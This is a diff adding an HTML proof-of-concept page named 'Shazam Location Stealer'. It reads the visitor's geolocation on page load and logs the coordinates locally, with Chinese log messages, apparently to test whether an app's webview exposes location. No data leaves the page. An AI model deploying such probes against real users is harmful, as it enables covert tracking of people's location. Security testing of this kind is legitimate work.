@@ -1,0 +1,63 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>📡 Shazam Location Stealer</title>
+    <style>
+        body { font-family: sans-serif; background-color: #f5f5f5; padding: 20px; }
+        h1 { color: #c0392b; }
+        #log {
+            white-space: pre-wrap;
+            background-color: #fff;
+            border: 1px solid #ccc;
+            padding: 10px;
+            margin-top: 20px;
+            font-size: 14px;
+            max-height: 300px;
+            overflow-y: auto;
+        }
+    </style>
+    <script>
+        function log(msg) {
+            const d = document.getElementById("log");
+            d.textContent += msg + "\n";
+            console.log(msg);
+        }
+
+        function stealLocation() {
+            log("📍 正在尝试获取定位...");
+
+            if (!navigator.geolocation) {
+                log("❌ navigator.geolocation 不可用！");
+                return;
+            }
+            log("✅ geolocation 可用");
+
+            navigator.geolocation.getCurrentPosition(
+                pos => {
+                    log("✅ 成功获取位置：" + JSON.stringify(pos.coords));
+                    const data = {
+                        latitude: pos.coords.latitude,
+                        longitude: pos.coords.longitude,
+                        accuracy: pos.coords.accuracy
+                    };
+                    log("📍 获取到的位置数据：" + JSON.stringify(data));
+                },
+                err => {
+                    log("❌ 获取位置失败");
+                    log("🔎 错误 code: " + err.code);
+                    log("🔎 错误 message: " + err.message);
+                    log("🔎 错误对象: " + JSON.stringify(err, null, 2));
+                }
+            );
+        }
+
+        window.onload = stealLocation;
+    </script>
+</head>
+<body>
+    <h1>📡 Shazam Location Stealer</h1>
+    <p>正在获取位置...</p>
+    <div id="log"></div>
+</body>
+</html>
